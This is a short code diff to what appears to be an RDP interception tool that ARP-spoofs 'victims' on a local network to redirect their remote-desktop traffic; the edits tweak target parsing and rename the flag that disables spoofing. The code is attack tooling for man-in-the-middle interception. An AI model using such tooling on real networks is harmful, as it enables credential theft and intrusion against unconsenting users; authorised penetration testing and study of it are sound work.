@@ -496,7 +496,7 @@ def _setup_credssp(args):
 
 
 def run(args):
-    victims = exclude_targets(expand_targets(args.targets), args.exclude)
+    victims = exclude_targets(expand_targets(args.targets or ""), args.exclude)
     servers = expand_targets(args.target)
     if not servers:
         sys.exit("[!] --target empty (RDP server(s) to intercept)")
@@ -526,7 +526,7 @@ def run(args):
     shutdown = Shutdown()
     spoofer = None
     enable_redirects(args, shutdown, [port], port, servers)
-    if not (args.no_arp or args.observe_only):
+    if not (args.no_arp or args.no_spoofing):
         # poison the victims AGAINST the RDP servers (direct intra-subnet traffic)
         # AND the gateway (servers outside the subnet).
         spoofer = ARPSpoofer(victims, args.gateway, args.interface,
